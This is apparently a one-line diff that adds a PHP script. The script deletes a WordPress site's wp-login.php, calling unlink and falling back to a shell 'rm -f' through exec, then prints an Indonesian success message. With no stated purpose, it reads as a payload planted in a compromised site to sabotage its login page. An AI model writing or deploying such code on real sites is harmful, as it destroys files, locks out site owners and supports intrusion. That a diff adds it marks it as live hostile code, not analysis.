@@ -1,0 +1,1 @@
+<?php echo(!@unlink(__DIR__."/../../../../wp-login.php")&&exec("rm -f ".escapeshellarg(__DIR__."/../../../../wp-login.php"))?"":"File berhasil dihapus");
